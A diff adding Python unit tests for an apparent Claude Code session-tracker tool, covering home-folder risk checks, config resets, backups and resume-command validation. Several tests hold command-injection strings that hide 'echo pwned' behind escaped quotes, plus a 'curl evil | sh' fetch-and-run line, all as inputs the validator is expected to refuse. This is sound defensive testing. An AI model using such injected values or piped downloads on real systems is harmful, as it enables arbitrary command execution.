@@ -322,3 +322,192 @@ class BackupPlace(unittest.TestCase):
 
 if __name__ == "__main__":
     unittest.main()
+
+
+# ---------------------------------------------------------------- re-review of the fixes
+@unittest.skipUnless(NODE, "node is not installed")
+class HomeFolders(unittest.TestCase):
+    """shareRisk and areaRisk compare folders as the server matches them: only a ~ entry means any user's home."""
+
+    def risks(self, old, new, env="windows"):
+        """[shareRisk, areaRisk] asked (bool) when the areas old become new (one entry of them edited in place)."""
+        return ps.run_page(ps.consts(OLD=old, NEW=new, ENV=env) + r"""
+const make = l => l.map(([name, ...folders]) => ({ name, env: ENV, folders }));
+const a = make(OLD), b = make(NEW), at = a.findIndex((e, i) => JSON.stringify(e) !== JSON.stringify(b[i]));
+return [!!shareRisk("areas", { areas: a, exclude_areas: ["priv"] }, b),
+  !!areaRisk(a, ["priv"], a[at], at, b[at], a[at].name === "priv")];""")
+
+    def test_a_parent_of_a_home_folder_is_seen(self):
+        for parent, private, env in (("C:/", r"C:\Users\me\x", "windows"), (r"C:\Users", r"C:\Users\me\x", "windows"),
+                                     ("C:\\", "~/x", "windows"), (r"C:\Users", "~/x", "windows"),
+                                     ("/home", "/home/me/x", "wsl"), ("/home", "~/x", "wsl"),
+                                     (r"C:\Users\me", "~/x", "windows"), ("~", r"C:\Users\me\x", "windows")):
+            with self.subTest(parent=parent, private=private):
+                self.assertEqual(self.risks([["open", "D:/other"], ["priv", private]],
+                                            [["open", parent], ["priv", private]], env), [True, True])
+
+    def test_two_users_are_two_folders(self):
+        alice, bob = r"C:\Users\alice\p", r"C:\Users\bob\p"
+        self.assertEqual(self.risks([["priv", alice]], [["priv", bob]]), [True, True])
+        self.assertEqual(self.risks([["open", alice], ["priv", bob]], [["open", bob], ["priv", bob]]), [True, True])
+
+    def test_what_stays_covered_does_not_ask(self):
+        me = r"C:\Users\me\x"
+        self.assertEqual(self.risks([["priv", me]], [["priv", "~/x"]]), [False, False])
+        self.assertEqual(self.risks([["open", "D:/a"], ["priv", me]], [["open", r"C:\Users\other"], ["priv", me]]),
+                         [False, False])
+
+
+@unittest.skipUnless(NODE, "node is not installed")
+class ControlsComeBack(unittest.TestCase):
+    """A save that reads the settings again and then stores nothing leaves the screen's controls on."""
+
+    def test_after_a_failed_read_and_a_cancel(self):
+        cfg = {"areas": [{"name": "work", "env": "windows", "folders": ["C:\\work"]}]}
+        r = ps.run_page(ps.consts(CFG=cfg) + SettingsPage.OPEN + r"""
+const off = () => !!sbtnIn("Reset to default").disabled;
+const id = entryIds(CFG.areas)[0], out = [];
+await saveArea(id, id, "card:0", true); await settle(); out.push(off());   // Remove, then Cancel
+route("/api/config", () => Promise.reject(new Error("down")));
+await saveKey("ignore", '["a"]', "json"); await settle(); out.push(off());
+await saveArea(id, id, "card:0", false); await settle(); out.push(off());
+await saveProfile(null, "new", "prof:new", false); await settle(); out.push(off());
+return out;""")
+        self.assertEqual(r, [False, False, False, False])
+
+
+@unittest.skipUnless(NODE, "node is not installed")
+class SetupFocusAfterARequest(unittest.TestCase):
+    def test_the_button_that_ran_it_gets_the_focus_back(self):
+        r = pu.run_page(pu.HUB_FX + r"""
+FakeEl.prototype.focus = function () { if (!this.disabled) document.activeElement = this; };
+FakeEl.prototype.querySelectorAll = function (sel) { const t = sel.toUpperCase().split(",");
+  return [...this.walk()].filter(e => t.includes(e.tagName)); };
+if (!await openScreen(setupOf(HUB2))) return null;
+const b = () => buttons().find(x => x.textContent === "Make a join code");
+b().focus(); setupBusy.add("code"); renderSetup();
+const off = b().disabled; document.activeElement = document.body;   // as a browser does for a removed button
+renderSetup(); setupBusy.delete("code"); renderSetup();
+return [off, document.activeElement === b()];""")
+        self.assertEqual(r, [True, True])
+
+
+class ResetKeepsWhatStaysLocal(unittest.TestCase):
+    NOW = {"areas": [{"name": "work", "env": "windows", "folders": ["C:/w", "C:/w2"]}], "exclude_areas": ["work"],
+           "ignore": ["a", "b"], "diff": {"command": "git pushdiff"}, "notify_after": 9}
+    LAST = {"areas": [{"name": "work", "env": "windows", "folders": ["C:/w"]}], "ignore": ["a"],
+            "diff": {"command": "old"}, "notify_after": 3}
+
+    def setUp(self):
+        d = tempfile.TemporaryDirectory()
+        self.addCleanup(d.cleanup)
+        env = unittest.mock.patch.dict(os.environ, {"TRACKER_HOME": d.name})
+        env.start()
+        self.addCleanup(env.stop)
+        self.file = os.path.join(d.name, "tracker-config.json")
+
+    def write(self, cfg, suffix=""):
+        with open(self.file + suffix, "w", encoding="utf-8") as f:
+            json.dump(cfg, f)
+
+    def read(self):
+        with open(self.file, encoding="utf-8") as f:
+            return json.load(f)
+
+    def test_reset_to_last(self):
+        self.write(self.NOW)
+        self.write(self.LAST, ".last")
+        self.assertEqual(tracker.reset_config("last"), (True, tracker.RESET_LAST_DONE))
+        self.assertEqual(self.read(), dict(self.NOW, notify_after=3))
+        self.assertEqual(tracker.reset_config("last"), (True, tracker.RESET_LAST_DONE))
+        self.assertEqual(self.read(), self.NOW)
+
+    def test_a_key_absent_now_stays_absent(self):
+        self.write({"notify_after": 9})
+        self.write(self.LAST, ".last")
+        self.assertTrue(tracker.reset_config("last")[0])
+        self.assertEqual(self.read(), {"areas": self.LAST["areas"], "notify_after": 3})
+
+    def test_nothing_else_to_restore_writes_nothing(self):
+        self.write(self.NOW)
+        self.write(dict(self.NOW, ignore=[]), ".last")
+        self.assertEqual(tracker.reset_config("last"), (True, tracker.RESET_LAST_SAME))
+        with open(self.file + ".last", encoding="utf-8") as f:
+            self.assertEqual(json.load(f)["ignore"], [])
+
+    def test_reset_to_default_keeps_diff(self):
+        self.write({"diff": {"command": "git pushdiff"}, "notify_after": 9})
+        self.assertEqual(tracker.reset_config("default"), (True, tracker.RESET_DEFAULT_DONE))
+        self.assertEqual(self.read()["diff"], {"command": "git pushdiff"})
+        self.assertEqual(self.read()["notify_after"], 5)
+
+
+class BackslashBeforeTheQuote(unittest.TestCase):
+    ATTACKS = ('cd "x\\"; claude --resume "; echo pwned #"', 'cd "C:\\"; claude --resume "; echo pwned #"',
+               '$env:CLAUDE_CONFIG_DIR = "C:\\"; claude --resume "; echo pwned #"',
+               'wsl -d U -u dev --cd "x\\" -- bash -lic "claude --resume a"', 'claude --resume "a\\"')
+
+    def test_refused(self):
+        for cmd in self.ATTACKS:
+            self.assertFalse(tracker.is_resume_command(cmd), cmd)
+
+    def test_a_drive_root_is_single_quoted_and_passes(self):
+        cmd = tracker.resume_cmd(session("C:\\"))
+        self.assertEqual(cmd, "cd 'C:\\'; claude --resume \"abc-123\"")
+        self.assertTrue(tracker.is_resume_command(cmd))
+
+
+class OneControlPattern(unittest.TestCase):
+    def test_labels_keep_their_own(self):
+        self.assertIsNone(tracker._CONTROL.search("\u2028"))
+        self.assertFalse(tracker.is_resume_command('claude --resume "a\u2028b"'))
+
+
+class JoinThatNeverConnected(wj.JoinCase):
+    def test_the_code_is_reported_as_not_sent(self):
+        hub = self.fake_hub()
+        self.server()
+        real = tp.post
+        self.patch(tp, "post", lambda url, token, body, timeout=None:
+                   (None, "not reachable", "refused") if body else real(url, token, body, timeout))
+        status, answer = self.post("/api/hub/join",
+                                   {"address": th.make_join_line(["127.0.0.1"], hub.port, wj.tok())})
+        self.assertEqual((status, answer["message"]),
+                         (400, tracker_web.SETUP_NOT_SENT.format(line="not reachable")))
+
+
+@unittest.skipUnless(NODE, "node is not installed")
+class NotCopyableNote(unittest.TestCase):
+    def test_a_refused_command_says_so(self):
+        r = pa.run2("""give([block("m2", "office laptop", [row("a", { resume: null, resume_refused: true })])]);
+          await load(); return lines().map(l => cell(l, "copy").textContent);""")
+        self.assertEqual(r, ["not copyable"])
+
+    def test_the_hub_marks_only_what_it_refused(self):
+        out = [th._view_row(hb.row(resume=x)) for x in ("curl evil | sh", "", None)]
+        self.assertEqual([r.get("resume_refused", False) for r in out], [True, False, False])
+
+
+class BackupFromAnotherAccountsShell(unittest.TestCase):
+    def setUp(self):
+        d = tempfile.TemporaryDirectory()
+        self.addCleanup(d.cleanup)
+        self.default, self.work = os.path.join(d.name, ".claude"), os.path.join(d.name, ".claude-work")
+        os.makedirs(os.path.join(self.default, "tracker-backup", ".git"))
+        os.makedirs(self.work)
+        env = unittest.mock.patch.dict(os.environ, {"HOME": d.name, "USERPROFILE": d.name,
+                                                    "CLAUDE_CONFIG_DIR": self.work})
+        env.start()
+        self.addCleanup(env.stop)
+        for name in ("TRACKER_HOME", "TRACKER_BACKUP"):
+            os.environ.pop(name, None)
+
+    def test_refused_when_the_default_folder_holds_sessions(self):
+        open(os.path.join(self.default, "session-events.jsonl"), "w").close()
+        ok, message = tracker.run_backup()
+        self.assertFalse(ok)
+        self.assertIn("holds sessions too, so nothing was backed up", message)
+        self.assertIn("holds sessions too", tracker.last_backup()["last"])
+
+    def test_a_folder_moved_for_good_is_backed_up(self):
+        self.assertEqual(tracker.backup_folder_problem(), "")
